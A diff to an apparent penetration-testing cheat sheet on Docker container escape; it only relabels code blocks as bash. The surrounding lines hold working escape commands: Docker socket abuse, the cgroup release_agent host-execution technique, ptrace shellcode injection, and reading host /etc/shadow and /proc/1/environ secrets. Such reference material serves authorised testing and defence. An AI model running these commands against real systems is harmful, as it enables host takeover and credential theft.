@@ -40,19 +40,19 @@ The first group runs inside a container; Docker inspection commands require daem
 <summary>Detection: Are We in a Container?</summary>
 
 {% code title="Docker flag file — present in all Docker containers" overflow="wrap" %}
-```text
+```bash
 ls /.dockerenv && echo "In Docker"
 ```
 {% endcode %}
 
 {% code title="cgroup shows docker — confirms container environment" overflow="wrap" %}
-```text
+```bash
 cat /proc/1/cgroup | grep -i docker
 ```
 {% endcode %}
 
 {% code title="Effective capabilities — high value indicates privileged container" overflow="wrap" %}
-```text
+```bash
 cat /proc/self/status | grep CapEff
 ```
 {% endcode %}
@@ -88,7 +88,7 @@ chroot /mnt/host /bin/bash
 {% endcode %}
 
 {% code title="Read host /etc/shadow after mounting host disk" overflow="wrap" %}
-```text
+```bash
 cat /mnt/host/etc/shadow
 ```
 {% endcode %}
@@ -100,19 +100,19 @@ cat /mnt/host/etc/shadow
 <summary>Docker Socket Escape</summary>
 
 {% code title="Check if Docker socket is mounted inside container" overflow="wrap" %}
-```text
+```bash
 ls -la /var/run/docker.sock
 ```
 {% endcode %}
 
 {% code title="Escape via Docker socket — mount host root and chroot" overflow="wrap" %}
-```text
+```bash
 docker -H unix:///var/run/docker.sock run -v /:/mnt -it ubuntu chroot /mnt
 ```
 {% endcode %}
 
 {% code title="Docker API via socket — list all containers" overflow="wrap" %}
-```text
+```bash
 curl -s --unix-socket /var/run/docker.sock http://localhost/containers/json
 ```
 {% endcode %}
@@ -130,7 +130,7 @@ mkdir /tmp/cgrp && mount -t cgroup -o rdma cgroup /tmp/cgrp && mkdir /tmp/cgrp/x
 {% endcode %}
 
 {% code title="Step 2: Set release_agent to writable path on host — runs on host when cgroup is empty" overflow="wrap" %}
-```text
+```bash
 echo 1 > /tmp/cgrp/x/notify_on_release
 host_path=$(sed -n 's/.*\perdir=\([^,]*\).*/\1/p' /etc/mtab)
 echo "$host_path/cmd" > /tmp/cgrp/release_agent
@@ -138,13 +138,13 @@ echo "$host_path/cmd" > /tmp/cgrp/release_agent
 {% endcode %}
 
 {% code title="Step 3: Write command to execute on host — e.g. reverse shell or copy /etc/shadow" overflow="wrap" %}
-```text
+```bash
 echo '#!/bin/sh' > /cmd && echo "id > $host_path/output" >> /cmd && chmod +x /cmd
 ```
 {% endcode %}
 
 {% code title="Step 4: Trigger escape — move PID into child cgroup then exit; check output file on host" overflow="wrap" %}
-```text
+```bash
 sh -c "echo $$ > /tmp/cgrp/x/cgroup.procs" && cat /output
 ```
 {% endcode %}
@@ -156,13 +156,13 @@ sh -c "echo $$ > /tmp/cgrp/x/cgroup.procs" && cat /output
 <summary>CAP_SYS_PTRACE Escape</summary>
 
 {% code title="Verify CAP_SYS_PTRACE capability is present" overflow="wrap" %}
-```text
+```bash
 cat /proc/self/status | grep CapEff
 ```
 {% endcode %}
 
 {% code title="Inject shellcode into host process via ptrace — achieves host code execution" overflow="wrap" %}
-```text
+```bash
 python3 inject.py <host_pid>
 ```
 {% endcode %}
@@ -180,19 +180,19 @@ crontab -l
 {% endcode %}
 
 {% code title="Host environment variables — may contain secrets, tokens, credentials" overflow="wrap" %}
-```text
+```bash
 cat /proc/1/environ
 ```
 {% endcode %}
 
 {% code title="Other container volumes — may expose data from other containers" overflow="wrap" %}
-```text
+```bash
 ls /var/lib/docker/volumes/
 ```
 {% endcode %}
 
 {% code title="List all running and stopped containers on host" overflow="wrap" %}
-```text
+```bash
 docker ps -a
 ```
 {% endcode %}
